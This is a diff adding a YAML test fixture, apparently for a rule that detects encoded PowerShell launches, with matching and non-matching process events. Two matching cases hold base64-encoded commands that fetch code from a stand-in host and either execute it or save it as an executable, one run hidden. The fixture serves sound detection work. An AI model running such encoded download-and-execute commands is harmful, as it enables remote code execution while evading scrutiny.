@@ -1,0 +1,16 @@
+match:
+- Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+  OriginalFileName: PowerShell.EXE
+  CommandLine: powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAiAGgAdAB0AHAAOgAvAC8AZQB4AGEAbQBwAGwAZQAuAGMAbwBtAC8AYQAiACkA
+- Image: C:\Program Files\PowerShell\7\pwsh.exe
+  CommandLine: '"pwsh.exe" -EncodedCommand JAB4AD0AMQA7ACAASQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAAaAB0AHQAcAA6AC8ALwBlAHgAYQBtAHAAbABlAC4AYwBvAG0ALwBhACAALQBPAHUAdABGAGkAbABlACAAYQAuAGUAeABlAA=='
+- Image: C:\Users\u\AppData\Local\Temp\renamed.exe
+  OriginalFileName: PowerShell.EXE
+  CommandLine: renamed.exe /e WwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKAAkAHMAKQA=
+no_match:
+- Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+  CommandLine: powershell.exe -enc RwBlAHQALQBDAGgAaQBsAGQASQB0AGUAbQAgAEMAOgAvAFUAcwBlAHIAcwAgAHwAIABTAG8AcgB0AC0ATwBiAGoAZQBjAHQAIABOAGEAbQBlAA==
+- Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+  CommandLine: powershell.exe -ExecutionPolicy Bypass -File update.ps1
+- Image: C:\Windows\System32\cmd.exe
+  CommandLine: cmd /c echo -enc RABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnAA==
